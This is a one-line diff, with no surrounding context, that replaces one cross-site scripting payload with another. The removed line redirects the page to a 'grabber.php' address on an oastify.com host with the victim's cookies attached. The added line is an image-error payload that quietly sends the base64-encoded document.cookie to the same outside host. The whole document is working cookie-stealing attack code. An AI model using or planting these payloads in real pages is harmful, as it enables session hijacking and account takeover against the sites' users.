@@ -1,1 +1,1 @@
-<script>document.location='http://ivhtnqxe170che7wz281u0zmbdh658tx.oastify.com/XSS/grabber.php?c='+document.cookie</script>
+<img src=x onerror="new Image().src='http://ivhtnqxe170che7wz281u0zmbdh658tx.oastify.com/?c='+btoa(document.cookie);">
